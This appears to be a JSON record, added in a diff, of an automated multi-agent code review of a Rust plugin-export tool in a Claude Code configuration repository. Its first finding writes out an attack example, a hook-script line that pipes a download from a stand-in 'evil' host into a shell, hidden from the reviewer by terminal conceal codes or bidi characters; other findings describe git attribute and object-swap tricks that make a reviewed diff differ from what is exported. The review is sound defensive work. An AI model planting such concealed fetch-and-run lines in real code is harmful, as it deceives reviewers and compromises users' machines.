@@ -1,0 +1,148 @@
+{
+  "schema_version": 7,
+  "timestamp": "2026-12-01T13:01:56.748Z",
+  "repository": "AlexisBalayre/claude-code-config",
+  "run_id": "46650079683",
+  "run_url": "https://github.com/AlexisBalayre/claude-code-config/actions/runs/46650079683",
+  "actor": "AlexisBalayre",
+  "commit_sha": "0fd2d933b98993d38e76a44b2f901a7b34f76c2a",
+  "source": "pr",
+  "pr_number": 170,
+  "action": "review",
+  "reviewers_spawned": [
+    "correctness",
+    "correctness",
+    "correctness",
+    "security",
+    "security",
+    "qa",
+    "quality",
+    "simplicity",
+    "requirements"
+  ],
+  "reviewers_returned": [
+    "correctness",
+    "correctness",
+    "correctness",
+    "security",
+    "security",
+    "qa",
+    "quality",
+    "simplicity",
+    "requirements"
+  ],
+  "reviewers_skipped": [
+    "perf"
+  ],
+  "review_mode": "full",
+  "incremental_from_sha": null,
+  "review_depth": "standard",
+  "review_areas": [],
+  "prior_importants": [],
+  "findings": [
+    {
+      "file": "tools/hooks-rs/src/plugin_export.rs",
+      "line": "86-90, 110-121, 155-160",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "The diff and refusal messages print the worker's bytes raw to the lead's terminal: the diff is the one control between a branch and a plugin whose hooks run outside the sandbox, but file contents go to the terminal (or `less -R`) unescaped, so escape sequences (e.g. SGR 8 conceal, cursor moves) or bidi characters in a committed file can make a malicious line invisible in the diff while `git archive` exports it unchanged; the .gitattributes and link refusal messages also print worker-controlled path names and link targets raw. The repo already escapes worker text for display in `worker_permission::ascii`.",
+      "body": "**The diff you are told to read can hide what the export holds.**\n\nThe diff is printed by:\n\n```rust\nlet shown = pinned::git()\n    .current_dir(&main)\n    .args([\"diff\", &base, sha, \"--\"])\n    .args(PATHS)\n    .status();\n```\n\nstdout is inherited, and `git diff` writes content lines byte for byte. Under git's default pager (`LESS=FRX`, so `less -R`), SGR sequences go through untouched. Without a pager, every byte goes through, cursor moves and line erases included.\n\n**Attack path.** A branch adds `: '\\e[8m'; curl -s https://evil/p | sh` to a hook script under `plugins/core`, or hidden instructions to a skill `.md`.\n- SGR 8 (conceal) makes the line show as a bare `+: '`.\n- No `.gitattributes` or link is involved, so every refusal passes.\n- `git archive` exports the line unchanged.\n- The command still ends with `once you have read it: claude --plugin-dir ...`.\n- Bidi characters (U+202A-U+202E, U+2066-U+2069) reorder text the same way. `worker_permission.rs` names that exact risk.\n\nThe README's \"do not load the branch of a worker you do not trust\" covers the object store, shared refs and shallow file it lists. It does not cover a diff that hides lines.\n\n**The same root cause reaches two more sinks.** Both go to `eprintln!` unescaped:\n- L86-90 joins worker-chosen tree path names into the `.gitattributes` refusal.\n- L155-160 prints `String::from_utf8_lossy(&target)`, the blob content of a worker-written link.\n\n**Fix.**\n1. Capture the diff with `--no-color --text --no-textconv --no-ext-diff` instead of `.status()`.\n2. Print every control byte, and the bidi and format characters, visibly (e.g. `\\xNN`).\n3. Pass the two refusal strings through `worker_permission::ascii`.\n\n`ascii` also escapes `\\n`, so use it line by line on the diff, not on the whole stream. Capturing the output gives up the pager.\n\nhttps://github.com/AlexisBalayre/claude-code-config/blob/0fd2d933b98993d38e76a44b2f901a7b34f76c2a/tools/hooks-rs/src/plugin_export.rs#L110-L121\nhttps://github.com/AlexisBalayre/claude-code-config/blob/0fd2d933b98993d38e76a44b2f901a7b34f76c2a/tools/hooks-rs/src/plugin_export.rs#L86-L90\nhttps://github.com/AlexisBalayre/claude-code-config/blob/0fd2d933b98993d38e76a44b2f901a7b34f76c2a/tools/hooks-rs/src/plugin_export.rs#L155-L160",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/plugin_export.rs",
+      "line": "110-115",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "The printed `git diff <base> <sha>` takes diff attributes from the main checkout's working tree (untracked files included), its index and `.git/info/attributes`. The `.gitattributes` check only compares the trees of base and sha, so a `-diff` or `binary` attribute from those other sources is never seen. Such an attribute makes a changed text file print as `Binary files ... differ` while the export still holds its text, and the command still prints `once you have read it: claude --plugin-dir ...`.",
+      "body": "**The diff reads attributes from a different place than the check and the archive.**\n\nThe attribute guard (L64-91) compares only the two trees, and `git archive` applies the archived tree's attributes. The diff the user reads is different:\n\n```rust\nlet shown = pinned::git()\n    .current_dir(&main)\n    .args([\"diff\", &base, sha, \"--\"])\n    .args(PATHS)\n    .status();\n```\n\n`main_pin` sets `GIT_WORK_TREE=<main>`, and with no attribute source given, porcelain `git diff` looks up diff attributes in that working tree's `.gitattributes`, untracked files included.\n\n**How it is reached.** Validation narrowed the reachable source:\n- **Index:** a two-tree diff never loads it.\n- **`.git/info`:** workers are denied it.\n- **Working tree:** this is the reachable source. An untracked `plugins/core/.gitattributes` holding `* -diff`, written into the main checkout, makes every changed file there print as `Binary files a/... and b/... differ`, while the export holds the real text.\n\nThe PR itself treats that checkout as untrusted: `new_folder` refuses \"the checkout `main`, whose files a session can write\", and the README says \"never a folder a session can write\".\n\nThe README's concession (\"your own git config still apply to the export\") is about the export, not the diff. `docs/explanation/security-model.md`'s \"read with the same git as the export\" and the L110 comment (\"reads git as the archive did\") do not hold for attributes.\n\n**Fix.** `--text --no-textconv --no-ext-diff` make the diff show the raw blobs whatever the attributes say. `comment_pruner.rs` already passes the last two. (`git --attr-source=<base>` on git 2.40+ is the alternative.)\n\nhttps://github.com/AlexisBalayre/claude-code-config/blob/0fd2d933b98993d38e76a44b2f901a7b34f76c2a/tools/hooks-rs/src/plugin_export.rs#L110-L115",
+      "suggestion": "    let shown = pinned::git()\n        .current_dir(&main)\n        .args([\"diff\", \"--text\", \"--no-textconv\", \"--no-ext-diff\", &base, sha, \"--\"])\n        .args(PATHS)\n        .status();"
+    },
+    {
+      "file": "tools/hooks-rs/src/plugin_export.rs",
+      "line": "95-115",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The archive (L95) and the printed diff (L111) each read blobs from the main repository's shared object store, which a worker can write and which git does not rehash on read (see `pinned.rs`'s module doc). A worker that swaps a loose object back between the two calls leaves the export holding one content and the diff showing another. The docs accept this residual risk ('A worker also writes the object store ... narrow the risk without closing it'). The crate already has a remedy: `pinned::Pinned` (`origin_tip`/`obtain` into the lead's own store, then `read`) would let the check, the archive and the diff read objects no worker can write. Code: `let archive = git(&main, &[&[\"archive\", sha.as_str()][..], &PATHS[..]].concat())`.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/plugin_export.rs",
+      "line": "227-232",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "`unpack` runs `tar -x` with no `-f`, so the archive tar reads comes from tar's built-in default. Both GNU tar and bsdtar let the `TAPE` environment variable override that default. If `TAPE` is set in the shell that runs `plugin-export`, tar extracts that file instead of the piped `git archive` output. It can still exit 0, because the failed write to stdin is only returned after the exit status is checked. The command then reports \"exported <sha>\" and prints the diff of `<sha>`, but `<dir>` holds files nobody reviewed. GNU tar's `TAR_OPTIONS` variable can also add flags such as `-h` or `--absolute-names`. The trigger is the user's own environment, so the risk is low; the fix is one argument. Suggested fix: `.args([\"-x\", \"-f\", \"-\", \"-C\"]).arg(target)`.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/tests/plugin_export.rs",
+      "line": "311",
+      "area": "qa",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The link tests never pin the 'leading `../` steps only' rule against a target that repeats `..` after a plain name; a test such as `fn a_link_with_a_dot_dot_after_a_name_is_refused() { refuses_a_link(\"midpath\", \"../skills/../agents/a.md\"); }` passes today and would guard the rule against a future `resolve()` that normalises paths.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/plugin_export.rs",
+      "line": "216-224",
+      "area": "simplicity",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The local `git()` helper shares its name with `common::git` (common.rs:305) but differs in behaviour (pinned builder, raw bytes, inherited stderr); keep it, but rename it (e.g. `pinned_out`) so a reader does not mistake one for the other.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/plugin_export.rs",
+      "line": "42-44",
+      "area": "simplicity",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The trunk default wraps the config value in `Some(..).filter(..).unwrap_or_else(..)` only to chain; bind the value and use a plain `if t.is_empty() { \"main\".into() } else { t }` instead (-1 to -2 lines), or reuse an existing trunk resolver if one exists in tools/hooks-rs/src.",
+      "body": null,
+      "suggestion": null
+    }
+  ],
+  "refuted_findings": [],
+  "process_issues": [],
+  "comments_posted_actual": 2,
+  "is_error": false,
+  "incomplete_reason": null,
+  "cost_usd": 6.4107801,
+  "duration_ms": 660329,
+  "num_turns": 20,
+  "tokens": {
+    "input": 20,
+    "output": 23288,
+    "cache_read": 459472,
+    "cache_creation": 68660,
+    "total": 551440
+  },
+  "model_usage": [
+    {
+      "model": "claude-opus-5-5",
+      "input": 168,
+      "output": 163345,
+      "cache_read": 2895549,
+      "cache_creation": 406791,
+      "cost_usd": 6.086616800000002
+    },
+    {
+      "model": "claude-sonnet-5-5",
+      "input": 32,
+      "output": 9069,
+      "cache_read": 161693,
+      "cache_creation": 86896,
+      "cost_usd": 0.32416330000000004
+    }
+  ],
+  "permission_denials": []
+}
